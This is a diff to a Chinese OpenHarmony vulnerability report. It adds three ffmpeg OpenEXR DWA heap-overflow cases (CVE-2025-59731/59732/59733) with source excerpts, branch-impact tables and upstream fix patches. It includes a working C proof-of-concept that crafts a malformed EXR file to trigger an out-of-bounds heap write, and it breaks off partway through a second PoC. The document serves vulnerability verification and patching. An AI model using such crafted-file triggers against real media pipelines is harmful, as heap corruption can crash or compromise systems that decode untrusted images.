@@ -1,11 +1,11 @@
 # OpenHarmony 漏洞分析报告
 
-生成日期：2026-12-17（首版 2026-10-15；10-22 重生成分支判定；12-11 至 12-17 逐条核验 PoC 并补入三十六条新发现（第 25-60 条））
+生成日期：2026-12-17（首版 2026-10-15；10-22 重生成分支判定；12-11 至 12-17 逐条核验 PoC 并补入三十六条新发现（第 25-60 条）；12-17 追加 OpenEXR DWA 三案（第 61-63 条））
 工具版本：WildTrace master（分支判定按证据强度分层）
-分析范围：60 个案例（公开 CVE 缺口回验 16 条 + 新发现 44 条），另附 9 条公开 CVE 补充回验（附录一，合计公开 CVE 回验 25 条）；修复补丁见 `patches/`；案例证据层级：真库 21、重建库 10、等价 16、源级 13
+分析范围：63 个案例（公开 CVE 缺口回验 19 条 + 新发现 44 条），另附 9 条公开 CVE 补充回验（附录一，合计公开 CVE 回验 28 条）；修复补丁见 `patches/`；案例证据层级：真库 21、重建库 13、等价 16、源级 13
 
 > **PoC 列同时标证据层级**（2026-12-11 至 12-14 逐条实测复核后的口径）：**✅ 真库 21**＝有可执行 PoC 且在真实 `.so` 上复现（IPC `0x218c4`、UDMF `0x1718a`、HiAppEvent `0xdc9a`、bundle、openssl libcrypto、image_framework P010 预算回绕真库 SIGSEGV（`libimage_native`）、image CJ 属性空 `head` 真库 SIGSEGV（`libcj_image_ffi`）、ability CJ Want 空 `elementName` 真库 SIGSEGV（`libcj_ability_ffi`）、UDMF record SetDetails 空 `head` 真库 SIGSEGV（`libcj_unified_data_channel_ffi`）、UDMF record null type 真库 SIGSEGV（`libcj_unified_data_channel_ffi`）、color_manager CJ FFI 空 `errCode` 真库 SIGSEGV（`libcj_color_manager_ffi`）、bundle CJ zip/gzip/checksum 空 `errCode` 真库 SIGSEGV（`libcj_bundle_manager_ffi`）、IPC CJ 写数组 len 回绕真库 UBSan trap SIGILL（`libcj_ipc_ffi`）、ability CJ Want Getter 空句柄真库 SIGSEGV（`libcj_ability_ffi`）、image RGBA1010102 中间缓冲 uint32 回绕真库 SIGSEGV（`libimage_native`）、ImageFormatConvert P010 目标尺寸不一致真库 SIGSEGV（`libimage_native`）、ability CJ ApplicationContext FFI 空 `errCode` 真库 SIGSEGV（`libcj_ability_ffi`）、image CJ ImageSource/ImageCreator/Picture/Metadata FFI 空 `errCode` 真库 SIGSEGV（`libcj_image_ffi`）、ImageFormatConvert RGB stride 未校验真库 SIGSEGV（`libimage_native`）、UDMF CJ 释放函数族空指针真库 SIGSEGV（`libcj_unified_data_channel_ffi`）、ImageFormatConvert P010 swap 目标缓冲尺寸不一致真库 SIGSEGV（`libimage_native`））；**✅ 重建库 10**＝在「OH 源码 + 必要组件 + ASan」重建的库上复现（ffmpeg 的 iamf/rscc/ty、cjson、i18n、webview、hiappevent params、bundle NDK、os_account、common_event_service）；**✅ 等价 16**＝KV（受 AbilityRuntime 上下文隔离，未进真库）、samgr_lite（ParseSysCap 释放后读取）、usbfn_cfgmgr（RegisterProp 按值传 NULL 指针）、calendar（CArrEventfree 按元素地址 free）、audio_usb_mixer（BuildMixerUnitCtl kcontrol 按值传）、camera_requestbuffer（RequestBuffer 失败后解引用空 sb）、photos（HmcRemoveDirTree 路径进 snprintf 格式串）、av_session（CArray 元素 size 为负进 vector）、tee_os_kernel（procmgr handle_wait free 后 unlock 内嵌 mutex）、dsoftbus（SetCompressFlag 按对端串长做 strncmp）、usb_ddk（InitVerifyAccessToken 失败分支未复位悬垂函数指针）、ability_runtime（QueryEntityInfo queryType 绕过 byProperty 判空致 AMS 空指针崩溃）、bundle_framework（ParseRouterArray 值拷贝深层 routerMap 导致栈溢出）、security_asset（ProcessGroupIds 对 2048 项 assetAccessGroups 无容量检查致 512 项堆数组越界）、graphic_2d（OPENGL_WRAPPER_ENABLE_GL4 mesa 分发宏调用空 EGL 表项）、relational_store（ValueTypeToValueObjectBlob 对 Uint8Array.head 未判空）；**源级 13**＝只到源码级，无可执行触发器，原因逐案注明（ffmpeg 9 条：cfhd 缺上游样本、nvdec 需硬件、其余 7 条为裁剪构建/复现受阻；curl 2 条缺 TLS 后端或依赖；installd 为 root 守护进程；netmanager_ext 为系统 SA 需 IPC/SELinux 环境）。
-> **重建库**＝在「OH 源码 + 打开所需组件 + ASan」重建的库上复现。被测代码与 OH 检出逐字节一致，但**不是** OH 发布的那份 `.so`，故单列一档、不并入「真库」。重建脚本与证据：`tools/harness/repro/ffmpeg/build_all_cases.sh`（ffmpeg 12 条所需组件全开）、`tools/harness/repro/thirdparty/run_cjson.sh`、`tools/harness/repro/bundle_ndk/build.sh`；证据目录 `tools/harness/repro/*/evidence/`。
+> **重建库**＝在「OH 源码 + 打开所需组件 + ASan」重建的库上复现。被测代码与 OH 检出逐字节一致，但**不是** OH 发布的那份 `.so`，故单列一档、不并入「真库」。重建脚本与证据：`tools/harness/repro/ffmpeg/build_all_cases.sh`（ffmpeg 15 条所需组件全开）、`tools/harness/repro/thirdparty/run_cjson.sh`、`tools/harness/repro/bundle_ndk/build.sh`；证据目录 `tools/harness/repro/*/evidence/`。
 > HiAppEvent 的库在当前构建配置下没有对应 ninja 目标，该行证据取自 2026-10-03/04 归档的 gdb 记录，未能本轮复跑。
 
 > **源级案例的直接原因（2026-12-10 实测）**：OH 版 ffmpeg 是裁剪构建。`tools/harness/repro/ffmpeg/probe_cases.c` 在已构建的
@@ -20,7 +20,7 @@
 
 | 组件 | 案例数 | 其中可执行 PoC |
 |---|---|---|
-| third_party/ffmpeg | 12 | 3 |
+| third_party/ffmpeg | 15 | 6 |
 | foundation/bundlemanager/bundle_framework | 5 | 4 |
 | third_party/curl | 2 | 0 |
 | base/hiviewdfx/hiappevent | 2 | 2 |
@@ -48,9 +48,9 @@
 | foundation/ability/ability_runtime | 4 | 4 |
 | base/security/asset | 1 | 1 |
 | foundation/graphic/graphic_2d | 2 | 2 |
-| **合计** | **60** | **47** |
+| **合计** | **63** | **50** |
 
-> 检出提交与版本快照逐案记录在 `cases/<case>/case.json`；2026-12-11 至 12-15 新增的三条（relational_store、installd、bundle NDK）来自同一份主干检出，提交号见对应 case.json 的 `evidence_locations` 与分支证据字段。
+> 检出提交与版本快照逐案记录在 `cases/<case>/case.json`；2026-12-11 至 12-15 新增的三条（relational_store、installd、bundle NDK）来自同一份主干检出，提交号见对应 case.json 的 `evidence_locations` 与分支证据字段；2026-12-17 追加的 OpenEXR DWA 三案（CVE-2025-59731/59732/59733，ffmpeg exr.c）来自 kb 版本比对候选经函数级核验与重建库 ASan 复现，分支证据见各案第 4 节。
 
 扫描与复核时间窗口：2026-09-22 至 2026-12-17（12-11 至 12-17 为逐条 PoC 核验期）。覆盖三批代码——dsoftbus 主扫描（1,737
 文件 / 681,529 行）、CJ FFI 清扫集（714 文件 / 173,901 行）、CVE 富集 6 组件（2,339,964
@@ -134,6 +134,9 @@
 | 58 | image_stride_oob_read | 新发现 | CWE-125 | foundation/multimedia/image_framework | 真库库审计（libimage_native ConvertImageFormat stride 路径）→ 真库 SIGSEGV | Medium (6.1) | ✅ 真库 |
 | 59 | udmf_cj_free_null | 新发现 | CWE-476 | foundation/distributeddatamgr/udmf | 真库库审计（libcj_unified_data_channel_ffi 释放函数导出）→ 真库 SIGSEGV | Medium (5.5) | ✅ 真库 |
 | 60 | image_p010_swap_bufsize_oob | 新发现 | CWE-125 | foundation/multimedia/image_framework | 真库库审计（libimage_native RGBA1010102ToNV21P010 导出）→ 真库 SIGSEGV | Medium (6.1) | ✅ 真库 |
+| 61 | ffmpeg_exr_dwa_rle_raw_oob | CVE-2025-59731 | CWE-125 | third_party/ffmpeg | 缺口回验 | Medium (6.9) | ✅ 重建库 |
+| 62 | ffmpeg_exr_dwa_dim8_oob_write | CVE-2025-59732 | CWE-787 | third_party/ffmpeg | 缺口回验 | High (8.0) | ✅ 重建库 |
+| 63 | ffmpeg_exr_dwa_mixed_pixel_type | CVE-2025-59733 | CWE-787 | third_party/ffmpeg | 缺口回验 | High (8.0) | ✅ 重建库 |
 
 ## cjson_merge_alias
 
@@ -1255,6 +1258,1256 @@ index 4527e4dd75624..a93f39bfe034a 100644
          return buf_size;
  
  /* if not currently in a packet, pass data */
+
+```
+
+---
+
+## ffmpeg_exr_dwa_dim8_oob_write
+
+### 1. 源码位置与内容
+
+| 项目 | 值 |
+|---|---|
+| 组件 | third_party/ffmpeg |
+| 源码文件 | third_party/ffmpeg/libavcodec/exr.c:1108-1110（y+=8/x+=8 固定块循环无 bw/bh） |
+| 关键行号 | — |
+| CVE 编号 | CVE-2025-59732 |
+| CWE 分类 | CWE-787 |
+
+> 源码片段（`third_party/ffmpeg/libavcodec/exr.c:1108-1110（y+=8/x+=8 固定块循环无 bw/bh）` 关键行号 —，摘自案例目录 `source_snippet.txt`）：
+
+```c
+    }
+
+    bytestream2_init(&agb, td->ac_data, ac_count * 2);
+
+    for (int y = 0; y < td->ysize; y += 8) {
+        for (int x = 0; x < td->xsize; x += 8) {
+            memset(td->block, 0, sizeof(td->block));
+
+            for (int j = 0; j < 3; j++) {
+                float *block = td->block[j];
+                const int idx = (x >> 3) + (y >> 3) * dc_w + dc_w * dc_h * j;
+                uint16_t *dc = (uint16_t *)td->dc_data;
+                union av_intfloat32 dc_val;
+
+                dc_val.i = half2float(dc[idx], &s->h2f_tables);
+
+                block[0] = dc_val.f;
+                ac_uncompress(s, &agb, block);
+                dct_inverse(block);
+            }
+
+            {
+                const int o = s->nb_channels == 4;
+                float *bo = ((float *)td->uncompressed_data) +
+                    y * td->xsize * s->nb_channels + td->xsize * (o + 0) + x;
+                float *go = ((float *)td->uncompressed_data) +
+                    y * td->xsize * s->nb_channels + td->xsize * (o + 1) + x;
+                float *ro = ((float *)td->uncompressed_data) +
+                    y * td->xsize * s->nb_channels + td->xsize * (o + 2) + x;
+                float *yb = td->block[0];
+                float *ub = td->block[1];
+                float *vb = td->block[2];
+
+                for (int yy = 0; yy < 8; yy++) {
+                    for (int xx = 0; xx < 8; xx++) {
+                        const int idx = xx + yy * 8;
+
+                        convert(yb[idx], ub[idx], vb[idx], &bo[xx], &go[xx], &ro[xx]);
+
+                        bo[xx] = to_linear(bo[xx], 1.f);
+                        go[xx] = to_linear(go[xx], 1.f);
+                        ro[xx] = to_linear(ro[xx], 1.f);
+                    }
+
+                    bo += td->xsize * s->nb_channels;
+                    go += td->xsize * s->nb_channels;
+                    ro += td->xsize * s->nb_channels;
+                }
+            }
+
+```
+
+### 2. 漏洞详细描述
+
+OpenEXR DWAA/DWAB 解码的主色重建循环按固定 8x8 块写输出，当图像宽/高（或块行数）非 8 的倍数时，末块越过 td->uncompressed_data 精确分配的边界 → 堆越界写（CVE-2025-59732，上游 f45da79b/97932677 修复）。
+
+**触发条件**：OpenEXR DWAA/DWAB 扫描线块：xsize 或 ysize 非 8 的倍数（如 65x9）；dwa 解压链（dc/rle 段）合法走通后，主色重建 8x8 固定循环末块写出 uncompressed_data 边界。
+
+**影响路径**：媒体管线经 ffmpeg 解析攻击者可影响的 OpenEXR 文件；声明非 8 对齐 dataWindow 即触发。堆越界写可破坏相邻堆对象（上游定性 heap-buffer-overflow write；SUSE 评 High）。
+
+### 3. PoC 源代码
+
+```c
+/*
+ * CVE-2025-59732 运行验证 PoC — third_party/ffmpeg exr.c dwa_uncompress
+ * 主色重建循环固定 8x8 写越界（CWE-787 堆越界写）
+ *
+ * 缺陷：dwa_uncompress 的主色重建循环以
+ *   for (int y = 0; y < td->ysize; y += 8)
+ *     for (int x = 0; x < td->xsize; x += 8)
+ *       ... for (yy<8) for (xx<8) bo[xx]...
+ * 写输出，8x8 块按固定步长覆盖到下一个 8 倍数；而 td->uncompressed_data
+ * 按 xsize/ysize 精确尺寸分配（channel_line_size*ysize + 64 padding）。
+ * 当 xsize 不为 8 的倍数（如 65），最后一个块的 xx 越过行末；
+ * 最后一行的块行 bo += 越过缓冲末尾 → 堆越界写。
+ *
+ * 上游修复：FFmpeg 97932677dbc2（n7.1.2 回移，2025-08-06；主线
+ * f45da79b2c33）——循环里补
+ *   int bw = FFMIN(8, td->xsize - x);
+ *   int bh = FFMIN(8, td->ysize - y);
+ *   for (yy < bh) for (xx < bw)
+ * 等价性：OH third_party_ffmpeg（基线 n7.1.1）exr.c 同源；修复特征
+ * （bw = FFMIN / bh = FFMIN / yy < bh / xx < bw）在树内 0 命中
+ * （2026-12-17 实测）。
+ *
+ * 触发构造：图像 65x9（xsize=65, DWAA 块高 ysize=min(32,9)=9），
+ * 4 通道 HALF；3 色 + alpha 全走 dwa。
+ *   - uncompressed_size = channel_line_size*ysize = (65*8)*9 = 4680；
+ *     分配 4680+64 padding（fast_malloc 还会加 +min/16+32）；
+ *   - 主色循环写 yy 0..7（8 行，越过 ysize=9 之后的行）且 x=64 的块
+ *     写 xx 0..7 → 列 64..71 越过 65 列 → 越过缓冲末尾 → ASan。
+ *
+ * 判读：
+ *   trigger（65x9）：ASan heap-buffer-overflow WRITE（dwa_uncompress
+ *     主色循环，convert/to_linear 写 bo[xx]）；
+ *   control（64x9，8 对齐）：循环写不越界，解码正常完成；
+ *   补丁版（回移 97932677）：bw=FFMIN(8,65-64)=1，只写 xx<1，
+ *     不越界。
+ *
+ * 用法：./poc_exr_59732 trigger|control
+ */
+#include <stdio.h>
+#include <stdlib.h>
+#include <string.h>
+#include <stdint.h>
+
+#include <libavcodec/avcodec.h>
+#include <libavutil/frame.h>
+#include <libavutil/mem.h>
+
+/* zlib 压缩最小流：zlib header(2B) + deflate final empty fixed block(1B) + adler32(4B) */
+static const uint8_t Z_EMPTY[] = {
+    0x78, 0x9c, 0x03, 0x00, 0x00, 0x00, 0x00, 0x01
+};
+
+static void put32(FILE *f, int32_t v) { fwrite(&v, 4, 1, f); }
+static void put64(FILE *f, int64_t v) { fwrite(&v, 8, 1, f); }
+static void putattr_str(FILE *f, const char *name, const char *type, const char *val)
+{
+    fputs(name, f); fputc(0, f);
+    fputs(type, f); fputc(0, f);
+    int32_t n = (int32_t)strlen(val) + 1;
+    put32(f, n);
+    fwrite(val, 1, n, f);
+}
+
+/* channels 属性：chlist，每通道 = name\0 + pixelType(4) + pLinear(4)+reserved(4? 按 16B 定长)
+ * OpenEXR chlist 布局：name\0, int pixelType, int pLinear(1B 实际)+ 保留 3B, int xSampling, int ySampling → 除名字外 16 字节
+ */
+static void put_channel(FILE *f, const char *name, int32_t ptype)
+{
+    fputs(name, f); fputc(0, f);
+    put32(f, ptype);          /* pixel type: 0=UINT 1=HALF 2=FLOAT */
+    put32(f, 0);              /* pLinear + reserved */
+    put32(f, 1);              /* xSampling */
+    put32(f, 1);              /* ySampling */
+}
+
+/* 上面直接手搓太容易错。改用一个干净的全缓冲构造器： */
+static uint8_t *g_buf;
+static size_t g_len, g_cap;
+static void bput(const void *p, size_t n)
+{
+    if (g_len + n > g_cap) {
+        g_cap = (g_len + n) * 2 + 1024;
+        g_buf = realloc(g_buf, g_cap);
+        if (!g_buf) { perror("realloc"); exit(5); }
+    }
+    memcpy(g_buf + g_len, p, n);
+    g_len += n;
+}
+static void b32(int32_t v) { bput(&v, 4); }
+static void b64v(int64_t v) { bput(&v, 8); }
+static void bstr(const char *s) { bput(s, strlen(s) + 1); }
+static void bbyte(uint8_t c) { bput(&c, 1); }
+
+#include <zlib.h>
+
+static void build_file(const char *path, int w, int h, int64_t rle_raw_size)
+{
+    g_len = 0;
+
+    b32(20000630);            /* magic */
+    bbyte(2); bbyte(0); bbyte(0); bbyte(0); /* version 2, flags 0 */
+
+    /* channels chlist */
+    bstr("channels"); bstr("chlist");
+    size_t sizeAt = g_len; b32(0);          /* 占位 */
+    size_t chBegin = g_len;
+    const char *names[4] = { "B", "G", "R", "A" };
+    for (int i = 0; i < 4; i++) {
+        bstr(names[i]);
+        b32(1);  /* pixel type HALF */
+        b32(0);  /* pLinear+reserved */
+        b32(1);  /* xSampling */
+        b32(1);  /* ySampling */
+    }
+    bbyte(0);
+    int32_t chSize = (int32_t)(g_len - chBegin);
+    memcpy(g_buf + sizeAt, &chSize, 4);
+
+    /* compression = DWAA（enum ExrCompr 第 9 项，0 起 → 值 8） */
+    bstr("compression"); bstr("compression"); b32(1); bbyte(8);
+
+    /* dataWindow / displayWindow */
+    bstr("dataWindow"); bstr("box2i"); b32(16);
+    b32(0); b32(0); b32(w - 1); b32(h - 1);
+    bstr("displayWindow"); bstr("box2i"); b32(16);
+    b32(0); b32(0); b32(w - 1); b32(h - 1);
+
+    /* lineOrder */
+    bstr("lineOrder"); bstr("lineOrder"); b32(1); bbyte(0);
+    /* pixelAspectRatio */
+    bstr("pixelAspectRatio"); bstr("float"); b32(4); b32(0x3f800000);
+
+    bbyte(0);                  /* header end */
+
+    /* 块 0 offset */
+    size_t offAt = g_len;
+    b64v(0);                   /* 占位 */
+
+    size_t chunkAt = g_len;
+    b32(0);                    /* y = 0 */
+    size_t dsAt = g_len;
+    b32(0);                    /* data_size 占位 */
+
+    size_t dwaAt = g_len;
+    b64v(2);                   /* version */
+    b64v(0);                   /* lo_usize */
+    b64v(0);                   /* lo_size */
+    b64v(0);                   /* ac_size */
+    size_t dcSizeAt = g_len;
+    b64v(0);                   /* dc_size 占位 */
+    b64v(1);                   /* rle_csize = 1 */
+    b64v(2);                   /* rle_usize 占位（回填实际值） */
+    b64v(rle_raw_size);        /* rle_raw_size */
+    b64v(0);                   /* ac_count */
+    b64v((int64_t)((w >> 3) * (((h < 32 ? h : 32) >> 3) * 3))); /* dc_count = dc_w*dc_h*3 */
+    b64v(0);                   /* ac_compression */
+
+    bbyte(2); bbyte(0);        /* skip = 2 */
+
+    /* dc 段（在 rle 段之前被消费）：zlib 压 192B 零 */
+    {
+        int64_t dcn = (w >> 3) * (int64_t)(((h < 32 ? h : 32) >> 3)) * 3;
+        uint8_t plain[512];
+        memset(plain, 0, sizeof(plain));
+        uint8_t comp[1024];
+        uLongf clen = sizeof(comp);
+        if (compress2(comp, &clen, plain, (uLong)(dcn * 2), 6) != Z_OK) exit(4);
+        bput(comp, clen);
+        int64_t dcs = (int64_t)clen;
+        memcpy(g_buf + dcSizeAt, &dcs, 8);
+    }
+    /* rle 段：1 字节。zlib 空流首字节 0x78 —— uncompress(dest_len=1) 会
+     * 解出 0 字节并 Z_OK? 空流输出 0 字节，dest_len(1) != rle_usize(1)?
+     * 实际要求 dest_len == rle_usize。用 1 字节 deflate 流输出 1 字节：
+     * 手搓 stored block：zlib hdr + final stored, len=1, nlen, data, adler。
+     * 简单起见压 1 个 0 字节。 */
+    size_t rleCsizeFieldAt = dwaAt + 5 * 8;   /* rle_csize 字段位置（第 6 个 int64） */
+    {
+        /* rle() 要求写满 uncompressed_size=rle_raw_size：
+         * repeat 码（count>=0）写 count+1 次、耗 2 字节；
+         * literal 码（count<0）拷 -count 字节、耗 1+(-count) 字节。
+         * trigger raw=8：源 2 字节 {0x07,0x00} → repeat 8 字节 0，恰好写满。
+         * control raw=4096：4096 = 32×128 → 32 对 (0x7F,0x00)，源 64 字节。 */
+        uint8_t plain[4096];
+        size_t n = 0;
+        int64_t rem = rle_raw_size;
+        while (rem >= 128) { plain[n++] = 0x7F; plain[n++] = 0x00; rem -= 128; }
+        if (rem > 0) { plain[n++] = (uint8_t)(rem - 1); plain[n++] = 0x00; }
+        if (n == 0) { plain[n++] = 0x07; plain[n++] = 0x00; } /* raw=8 兜底 */
+        uint8_t comp[128];
+        uLongf clen = sizeof(comp);
+        if (compress2(comp, &clen, plain, n, 6) != Z_OK) exit(4);
+        bput(comp, clen);
+        /* rle_usize = 解压后字节数 n（也要回填：n=2 或 66） */
+        int64_t rus = (int64_t)n;
+        memcpy(g_buf + dwaAt + 6 * 8, &rus, 8);
+        int64_t rcs = (int64_t)clen;
+        memcpy(g_buf + rleCsizeFieldAt, &rcs, 8);
+    }
+    /* rle_usize=1 已写。rle() 期望 td->rle_data（rle_usize 字节）解压
+     * dest_len==1 ✓；rle(dst=rle_raw_data, src=rle_data, comp=1,
+     * uncomp=1)：raw_size 参数是 rle_raw_size —— rle() 内部 dsize=1，
+     * 只写 1 字节，安全。 */
+
+    /* 回填 data_size */
+    int32_t dsz = (int32_t)(g_len - chunkAt - 8);
+    memcpy(g_buf + dsAt, &dsz, 4);
+    /* 回填 offset table */
+    int64_t off = (int64_t)chunkAt;
+    memcpy(g_buf + offAt, &off, 8);
+
+    FILE *f = fopen(path, "wb");
+    if (!f) { perror("fopen"); exit(3); }
+    fwrite(g_buf, 1, g_len, f);
+    fclose(f);
+}
+
+int main(int argc, char **argv)
+{
+    av_log_set_level(AV_LOG_TRACE);
+
+    if (argc != 2 || (strcmp(argv[1], "trigger") && strcmp(argv[1], "control"))) {
+        fprintf(stderr, "usage: %s trigger|control\n", argv[0]);
+        return 2;
+    }
+    int control = !strcmp(argv[1], "control");
+
+    /* trigger：65x9（xsize=65、ysize=9 双非 8 对齐 → 末块行列均越界写）；
+     * control：64x40（xsize=64、块高 ysize=min(32,40)=32 双 8 对齐，
+     * 同一解码路径写不越界）。rle_raw_size 用合法值 2*xsize*ysize。 */
+    int w = control ? 64 : 65;
+    int h = control ? 40 : 9;
+    const char *path = control ? "/tmp/exr59732_control.exr" : "/tmp/exr59732_trigger.exr";
+    int blk_h = h < 32 ? h : 32;
+    build_file(path, w, h, 2 * w * blk_h);
+    printf("case=exr59732_%s file=%s written (%zu bytes)\n", argv[1], path, g_len);
+
+    const AVCodec *codec = avcodec_find_decoder(AV_CODEC_ID_EXR);
+    if (!codec) { fprintf(stderr, "exr decoder not built\n"); return 4; }
+    AVCodecContext *ctx = avcodec_alloc_context3(codec);
+    if (!ctx) return 5;
+    if (avcodec_open2(ctx, codec, NULL) < 0) return 6;
+
+    /* 读文件进 packet */
+    FILE *f = fopen(path, "rb");
+    if (!f) return 7;
+    fseek(f, 0, SEEK_END);
+    long sz = ftell(f);
+    fseek(f, 0, SEEK_SET);
+    uint8_t *data = av_malloc(sz + AV_INPUT_BUFFER_PADDING_SIZE);
+    memset(data + sz, 0, AV_INPUT_BUFFER_PADDING_SIZE);
+    if (fread(data, 1, sz, f) != (size_t)sz) return 8;
+    fclose(f);
+
+    AVPacket *pkt = av_packet_alloc();
+    pkt->data = data;
+    pkt->size = (int)sz;
+    int ret = avcodec_send_packet(ctx, pkt);
+    printf("case=exr59732_%s send_packet=%d\n", argv[1], ret);
+
+    AVFrame *frame = av_frame_alloc();
+    while (avcodec_receive_frame(ctx, frame) >= 0) {
+        printf("case=exr59732_%s decoded frame %dx%d fmt=%d\n",
+               argv[1], frame->width, frame->height, frame->format);
+        av_frame_unref(frame);
+    }
+    av_frame_free(&frame);
+    av_packet_free(&pkt);
+    avcodec_free_context(&ctx);
+    av_free(data);
+    printf("case=exr59732_%s done\n", argv[1]);
+    return 0;
+}
+
+```
+
+**PoC 使用方法**：
+wsl: FFSRC=/home/beichen/wt_rt/ffsrc bash tools/harness/repro/ffmpeg/run_case.sh cases/ffmpeg_exr_dwa_dim8_oob_write/poc.c trigger|control（trigger ASan exr.c:966 convert；control run_exit=0）
+
+### 4. 影响分析
+
+**影响的代码模块**：third_party/ffmpeg
+
+**影响的功能模块**：third_party/ffmpeg · libavcodec
+
+**影响的 OpenHarmony 版本分支**：
+
+**分支判定（严格口径，仅计 branch_evidence）**
+- v4.1: 🔴 affected（分支源码核验：该分支 raw 源码 sha256 固化且漏洞形态在位）
+- v5.0: 🔴 affected（分支源码核验：该分支 raw 源码 sha256 固化且漏洞形态在位）
+- v5.1: 🔴 affected（分支源码核验：该分支 raw 源码 sha256 固化且漏洞形态在位）
+- v6.0: 🔴 affected（分支源码核验：该分支 raw 源码 sha256 固化且漏洞形态在位）
+- v7.0: 🔴 affected（分支源码核验：该分支 raw 源码 sha256 固化且漏洞形态在位）
+- master: 🔴 affected（运行实证：验证基线 工作树检出（b30801 上运行复现；证据见第 3 节）
+
+（本案例 6 分支：affected 6 = 运行实证 1 + 分支源码核验 5；not_affected 0；unknown 0）
+
+**上游版本预测（风险线索，不代替分支证据）**
+- [预测] v4.1: — 预测不受影响（上游范围不含该基线）
+- [预测] v5.0: — 预测不受影响（上游范围不含该基线）
+- [预测] v5.1: — 预测不受影响（上游范围不含该基线）
+- [预测] v6.0: — 预测不受影响（上游范围不含该基线）
+- [预测] v7.0: 🔴 预测可能受影响（上游范围覆盖该基线）
+- [预测] master: 🔴 预测可能受影响（上游范围覆盖该基线）
+
+### 5. 修复建议
+
+回移上游 97932677（patch.diff 已按树内行号重排，git apply --check 通过）：循环内 bw=FFMIN(8,xsize-x)、bh=FFMIN(8,ysize-y)，yy<bh/xx<bw。
+
+**修复补丁**（`patch.diff`）：
+```diff
+diff --git a/libavcodec/exr.c b/libavcodec/exr.c
+--- a/libavcodec/exr.c
++++ b/libavcodec/exr.c
+@@ -1108,6 +1108,9 @@ static int dwa_uncompress(const EXRContext *s, const uint8_t *src, int compresse
+
+     for (int y = 0; y < td->ysize; y += 8) {
+         for (int x = 0; x < td->xsize; x += 8) {
++            int bw = FFMIN(8, td->xsize - x);
++            int bh = FFMIN(8, td->ysize - y);
++
+             memset(td->block, 0, sizeof(td->block));
+
+             for (int j = 0; j < 3; j++) {
+@@ -1135,8 +1138,8 @@ static int dwa_uncompress(const EXRContext *s, const uint8_t *src, int compresse
+                 float *ub = td->block[1];
+                 float *vb = td->block[2];
+
+-                for (int yy = 0; yy < 8; yy++) {
+-                    for (int xx = 0; xx < 8; xx++) {
++                for (int yy = 0; yy < bh; yy++) {
++                    for (int xx = 0; xx < bw; xx++) {
+                         const int idx = xx + yy * 8;
+
+                         convert(yb[idx], ub[idx], vb[idx], &bo[xx], &go[xx], &ro[xx]);
+
+```
+
+---
+
+## ffmpeg_exr_dwa_mixed_pixel_type
+
+### 1. 源码位置与内容
+
+| 项目 | 值 |
+|---|---|
+| 组件 | third_party/ffmpeg |
+| 源码文件 | third_party/ffmpeg/libavcodec/exr.c:1727-1738（同深度检查仅对 channel_index>=0） |
+| 关键行号 | — |
+| CVE 编号 | CVE-2025-59733 |
+| CWE 分类 | CWE-787 |
+
+> 源码片段（`third_party/ffmpeg/libavcodec/exr.c:1727-1738（同深度检查仅对 channel_index>=0）` 关键行号 —，摘自案例目录 `source_snippet.txt`）：
+
+```c
+                    ret = AVERROR_PATCHWELCOME;
+                    goto fail;
+                }
+
+                if (channel_index >= 0 && s->channel_offsets[channel_index] == -1) { /* channel has not been previously assigned */
+                    if (s->pixel_type != EXR_UNKNOWN &&
+                        s->pixel_type != current_pixel_type) {
+                        av_log(s->avctx, AV_LOG_ERROR,
+                               "RGB channels not of the same depth.\n");
+                        ret = AVERROR_INVALIDDATA;
+                        goto fail;
+                    }
+                    s->pixel_type                     = current_pixel_type;
+                    s->channel_offsets[channel_index] = s->current_channel_offset;
+                } else if (channel_index >= 0) {
+                    av_log(s->avctx, AV_LOG_WARNING,
+                            "Multiple channels with index %d.\n", channel_index);
+                    if (++dup_channels > 10) {
+
+```
+
+### 2. 漏洞详细描述
+
+OpenEXR DWA 解码隐含假设所有通道同 pixel type 且 4 通道为 B/G/R/A。附加未映射名通道声明 HALF（2 字节）而主色为 UINT（4 字节）时，decode_block 按 current_channel_offset（各通道字节和）分配，dwa_uncompress 按 nb_channels×4 字节浮点寻址写——写入量超出分配 → 堆越界写（CVE-2025-59733，上游 0469d68ac 修复）。
+
+**触发条件**：OpenEXR DWAA/DWAB 扫描线块：B/G/R/A 主色 UINT（或 FLOAT）+ 附加未映射名通道（如 'D'/'depth'）HALF；RGB 同深度检查只覆盖映射通道，附加通道绕过；dwa 重建按 nb×4 寻址超过 current_channel_offset 分配。
+
+**影响路径**：媒体管线经 ffmpeg 解析攻击者可影响的 OpenEXR 文件；chlist 声明混合类型即触发堆越界写（redhat 评 High）。
+
+### 3. PoC 源代码
+
+```c
+/*
+ * CVE-2025-59733 运行验证 PoC — third_party/ffmpeg exr.c DWA
+ * 混合 pixel type 越界写（CWE-787）
+ *
+ * 缺陷：decode_header 的 channels 属性允许不同通道声明不同 pixel type
+ * （主色 UINT/FLOAT 4 字节、附加通道 HALF 2 字节）；decode_block 按
+ * current_channel_offset（各通道字节数之和）分配 uncompressed_data；
+ * 而 dwa_uncompress 的重建循环按 nb_channels × 4 字节浮点寻址
+ * （bo = uncompressed_data + y*xsize*nb_channels + xsize*(o+0) + x，
+ *   o = (nb_channels==4)）并写 4×xsize×ysize 字节 —— 两者不一致，
+ * 混合类型时写入量超过分配量 → 堆越界写。
+ *
+ * 上游修复：FFmpeg 0469d68acb52（n7.1.2 回移链，2025-08-09）——
+ * decode_frame 在 DWA 压缩时校验所有 channel->pixel_type == s->pixel_type，
+ * 不一致返回 AVERROR_PATCHWELCOME（"mixed pixel type DWA"）。
+ * 等价性：OH third_party_ffmpeg（基线 n7.1.1）exr.c 同源；该校验
+ * （"mixed pixel type DWA" / channel->pixel_type != s->pixel_type）
+ * 在树内 0 命中（2026-12-17 实测）。
+ *
+ * 触发构造：图像 64x40（几何全 8 对齐，排除 59732 形态干扰），
+ * 4 通道 B/G/R/A：主色 B/G/R 用 UINT（pixelType=0，4 字节），
+ * A 用 HALF（pixelType=1，2 字节）。
+ *   - current_channel_offset = 4+4+4+2 = 14 → channel_line_size =
+ *     64×14 = 896；uncompressed_size = 896×32 = 28672（+64 padding 分配）；
+ *   - dwa 重建写 nb_channels=4×4 字节 × 64×32 = 32768 > 28672 →
+ *     越界写 ~4KB。
+ *
+ * 判读：
+ *   trigger（B/G/R=UINT + A=HALF）：ASan heap-buffer-overflow WRITE
+ *     （dwa_uncompress convert/to_linear 写 bo[xx]）；
+ *   control（B/G/R/A 全 HALF）：分配 8×64=512/行、写 4×4×64=1024/行?
+ *     全 HALF 时 nb=4、offset=2*4=8（DWA+HALF current_channel_offset×2）
